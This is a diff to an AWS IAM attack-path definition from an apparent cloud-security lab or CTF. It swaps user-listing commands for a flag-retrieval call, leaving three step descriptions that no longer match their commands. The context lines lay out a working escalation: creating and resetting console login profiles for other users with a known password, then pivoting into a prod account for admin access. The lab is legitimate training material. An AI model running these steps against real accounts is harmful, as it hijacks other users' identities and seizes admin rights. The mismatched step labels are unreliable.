@@ -4,7 +4,7 @@ attackMap:
       label: "Dev Starting User"
       type: principal
       subType: iam-user
-      arn: "arn:aws:iam::{dev_account_id}:user/pl-pathfinding-starting-user-dev"
+      arn: "arn:aws:iam::{dev_account_id}:user/pl-dev-multi-hop-both-sides-starting-user"
       access:
         type: assumed-breach-credentials
       description: >
@@ -103,7 +103,7 @@ attackMap:
         - "After setting the login profile, authenticate as pl-Josh and use sts:AssumeRole to pivot into the prod account via any roles that trust dev admin principals."
       commands:
         - description: "List users to identify high-value targets"
-          command: "aws iam list-users"
+          command: "aws ssm get-parameter --name /pathfinding-labs/flags/multi-hop-both-sides-to-admin --query 'Parameter.Value' --output text"
         - description: "Check whether pl-Josh already has a login profile"
           command: "aws iam get-login-profile --user-name pl-Josh"
         - description: "Create a login profile for pl-Josh with a known password"
@@ -131,13 +131,13 @@ attackMap:
         - "Use iam:UpdateLoginProfile on pl-Jeremy to set a password you control — this resets the existing console password and grants you admin access in the prod account."
       commands:
         - description: "List prod users to identify the admin target"
-          command: "aws iam list-users"
+          command: "aws ssm get-parameter --name /pathfinding-labs/flags/multi-hop-both-sides-to-admin --query 'Parameter.Value' --output text"
         - description: "Check whether pl-Jeremy already has a login profile"
           command: "aws iam get-login-profile --user-name pl-Jeremy"
         - description: "Update the login profile for pl-Jeremy in prod"
           command: "aws iam update-login-profile --user-name pl-Jeremy --password 'Pathfinding@Labs1!' --no-password-reset-required"
         - description: "Verify admin access in the prod account"
-          command: "aws iam list-users"
+          command: "aws ssm get-parameter --name /pathfinding-labs/flags/multi-hop-both-sides-to-admin --query 'Parameter.Value' --output text"
 
     - from: jeremy-user
       to: ctf-flag
